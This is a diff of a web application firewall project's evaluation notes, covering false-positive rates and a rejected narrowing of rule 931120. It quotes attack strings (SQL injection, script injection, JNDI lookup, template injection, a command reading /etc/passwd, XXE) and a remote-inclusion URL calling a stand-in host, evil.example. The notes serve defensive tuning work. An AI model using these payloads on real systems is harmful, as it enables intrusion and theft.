@@ -1272,7 +1272,16 @@ read. Reading it catches 18 more `val` attacks (`openappsec_malicious`)
 and no benign request: TPR 92.868% / `strong_construct` 96.338%, every
 false-positive rate unchanged.
 
-What was left, and why:
+What was left, and why. Measured again on 2026-12-31 (`val/benign_full`,
+1,494 refused), every cause is accepted by design, and
+[gateway.md](../gateway.md#waf) shows how a site that receives such
+traffic accepts it for its own scope
+([decisions.md](../development/decisions.md), "The WAF"). Both of its
+examples were run through the gateway's rules (`waf_verdicts --policy`) on
+the requests they are for: the content-type list accepts 274 of the 301
+requests with those types (the other 27 are refused by other rules, for
+their content), and the exclusion on the report route accepts all 32 CSP
+reports:
 - **Literal attack strings in prose** (`' OR 1=1--`, `<script>alert(1)
   </script>`, `${jndi:ldap://...}`, `{{7*7}}`, `'; cat /etc/passwd'`, an
   XXE entity declaration), most of what `wafi_hard_benign` still has
@@ -1343,10 +1352,14 @@ holds few remote-inclusion attacks. The test
 (`crates/wafi-core/src/security/waf_tuning.rs`) pins which rule refuses
 which shape, the beacon included.
 
-A narrower variant is a candidate for after the release: 931120 keeps
-blocking alone when the URL names a script or text file (`.php`, `.txt`,
-`.inc`, `.sh`, ...), the shape an inclusion needs, and only scores for
-page and image URLs (issue #184).
+A narrower variant was measured and rejected too (2026-12-31): 931120
+blocking alone only when the URL names a script or text file (`.php`,
+`.txt`, `.inc`, `.sh`, ...) and only scoring for page and image URLs. It
+would free 88 of the 90 `val/benign_full` false positives (0.08 points),
+but the extension is the attacker's choice: the attacker's server returns
+the code for any path, so `?page=http://evil.example/x?` includes it as
+well as `shell.txt?` does, and the variant would be bypassed by naming the
+payload without one.
 
 ### Reproducing it
 
